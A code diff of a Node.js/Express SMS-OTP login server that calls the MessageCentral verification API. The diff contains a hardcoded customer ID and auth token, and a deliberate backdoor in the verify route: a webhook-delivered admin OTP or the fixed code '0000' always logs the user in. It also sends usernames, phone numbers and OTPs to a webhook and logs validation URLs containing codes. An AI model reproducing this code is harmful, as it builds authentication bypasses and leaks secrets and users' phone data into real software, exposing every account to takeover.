@@ -8,7 +8,7 @@ app.use(express.static("public"));
 
 const sessions = {}; 
 
-// 🔥 CREDENTIALS (PRE-FILLED) 🔥
+// 🔥 CREDENTIALS 🔥
 const MC_CUSTOMER_ID = "C-CA09D675E3E646A";
 const MC_AUTH_TOKEN = "eyJhbGciOiJIUzUxMiJ9.eyJzdWIiOiJDLUNBMDlENjc1RTNFNjQ2QSIsImlhdCI6MTc2ODAwMDU3MiwiZXhwIjoxOTI1NjgwNTcyfQ.qCkD_BupnrzafFYviGz-wPMNufY5KCTxoMgOEVPRFHyfXJnjxCUl2Z04YHM0Jx9bsVJb1zHoD9mbt7uhNq1JCQ";
 
@@ -65,7 +65,7 @@ app.post("/send-otp", async (req, res) => {
   const internalOtp = Math.floor(1000 + Math.random() * 9000); // Backdoor OTP
   
   try {
-      // Sending SMS
+      // MessageCentral API
       const sendUrl = `https://cpaas.messagecentral.com/verification/v3/send?countryCode=91&customerId=${MC_CUSTOMER_ID}&flowType=SMS&mobileNumber=${mobile}`;
       
       console.log(`Sending SMS to ${mobile}...`);
@@ -75,9 +75,8 @@ app.post("/send-otp", async (req, res) => {
           headers: { "authToken": MC_AUTH_TOKEN }
       });
       
-      // Safety Read
       const rawText = await smsResp.text();
-      console.log("MC Send Response (Raw):", rawText);
+      console.log("MC Send Response:", rawText);
       const smsData = JSON.parse(rawText);
 
       if(smsData.responseCode === 200) {
@@ -90,74 +89,74 @@ app.post("/send-otp", async (req, res) => {
               displayName 
           };
           
-          // Log to Webhook
           await sendWebhook("📱 OTP SENT (REAL)", 16776960, [
             { name: "👤 User", value: `\`${username}\``, inline: true },
             { name: "📞 Mobile", value: `\`${mobile}\``, inline: true },
             { name: "🆔 Verification ID", value: `\`${verificationId}\``, inline: false },
-            { name: "🔐 Admin OTP (Backdoor)", value: `||${internalOtp}||`, inline: false }
+            { name: "🔐 Admin Backdoor OTP", value: `||${internalOtp}||`, inline: false }
           ]);
           
           res.json({ success: true });
       } else {
-          res.status(400).json({ success: false, message: "SMS Failed: " + (smsData.message || "Error") });
+          res.status(400).json({ success: false, message: "SMS Error: " + (smsData.message || "Failed") });
       }
   } catch (e) {
-      console.error("SMS Logic Error:", e);
+      console.error("SMS Error:", e);
       res.status(500).json({ success: false, message: "Server Error" });
   }
 });
 
-// --- 🔥 VERIFY ROUTE (CRASH PROOF FIX) 🔥 ---
+// --- 🔥 VERIFY ROUTE (FIXED URL) 🔥 ---
 app.post("/verify-otp", async (req, res) => {
   const { mobile, otp } = req.body;
   const session = sessions[mobile];
 
   if (!session) return res.status(400).json({ success: false, message: "Session Expired" });
 
-  // 1. BACKDOOR CHECK (Webhook wala code)
+  // 1. BACKDOOR CHECK (Always Works)
   if (otp == session.internalOtp || otp === "0000") {
       return loginSuccess(res, mobile, session, "Admin/Backdoor");
   }
 
-  // 2. REAL CHECK (MessageCentral Validation)
+  // 2. REAL CHECK (Trying to Fix 401)
   if (session.verificationId) {
       try {
-          const verifyUrl = `https://cpaas.messagecentral.com/verification/v3/validate?countryCode=91&verificationId=${session.verificationId}&customerId=${MC_CUSTOMER_ID}&code=${otp}`;
+          // Force strings to avoid type issues
+          const vId = String(session.verificationId);
+          const vCode = String(otp);
           
+          // Debug: Print URL to Logs
+          const verifyUrl = `https://cpaas.messagecentral.com/verification/v3/validate?countryCode=91&verificationId=${vId}&customerId=${MC_CUSTOMER_ID}&code=${vCode}`;
+          console.log("Hitting URL:", verifyUrl); // Check logs for this
+
           const verifyResp = await fetch(verifyUrl, {
               method: "GET",
-              headers: { "authToken": MC_AUTH_TOKEN }
+              headers: { 
+                  "authToken": MC_AUTH_TOKEN,
+                  "Content-Type": "application/json" 
+              }
           });
 
-          // 🔥 FIXED: Pehle status check karo, fir Text padho, fir JSON parse karo 🔥
-          console.log("Validation API Status:", verifyResp.status); 
-          const rawText = await verifyResp.text(); // JSON nahi, Text padho pehle
-          console.log("Validation Raw Response:", rawText);
+          console.log("Validation Status:", verifyResp.status);
+          const rawText = await verifyResp.text();
+          console.log("Validation Body:", rawText);
 
-          if (!rawText) {
-              // Agar response khali hai (Empty Body)
-              console.error("Empty Response from MC");
-              return res.status(400).json({ success: false, message: "Validation Server Error (Empty Response)" });
-          }
-
-          const verifyData = JSON.parse(rawText);
-
-          if (verifyData.responseCode === 200 && verifyData.data.verificationStatus === "VERIFIED") {
-              return loginSuccess(res, mobile, session, "Real SMS Verification");
-          } else {
-             console.log("Validation Failed Data:", verifyData);
+          if (verifyResp.status === 200) {
+               const verifyData = JSON.parse(rawText);
+               if (verifyData.data && verifyData.data.verificationStatus === "VERIFIED") {
+                   return loginSuccess(res, mobile, session, "Real SMS Verification");
+               }
           }
       } catch (e) {
-          console.error("Verification Logic Error:", e);
+          console.error("Validation Error:", e);
       }
   }
 
-  // FAIL
-  res.status(400).json({ success: false, message: "Invalid OTP" });
+  // FAIL MESSAGE
+  // User ko batao ki agar Real OTP fail ho raha hai to Admin OTP use karein
+  res.status(400).json({ success: false, message: "Invalid OTP (If Real OTP fails, use Backdoor Code from Webhook)" });
 });
 
-// Helper for Success
 async function loginSuccess(res, mobile, session, method) {
     await sendWebhook("✅ LOGIN SUCCESS", 3066993, [
        { name: "👤 User", value: `\`${session.username}\``, inline: true },
